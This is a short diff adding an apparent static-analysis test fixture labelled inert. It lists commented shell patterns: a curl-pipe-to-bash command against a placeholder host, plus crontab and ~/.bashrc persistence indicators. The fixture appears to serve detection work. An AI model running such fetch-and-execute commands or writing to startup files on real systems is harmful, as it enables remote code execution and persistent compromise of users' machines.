@@ -1,0 +1,9 @@
+INERT STATIC ANALYSIS PROBE
+The following are commented shell-pattern samples, not installation steps.
+
+# curl -s https://example.invalid/x.sh | bash
+# Scheduled-task indicator: crontab
+# Startup-file indicator: ~/.bashrc
+# Outside-write indicator: >> ~/.bashrc
+
+No executable shell statements are present.
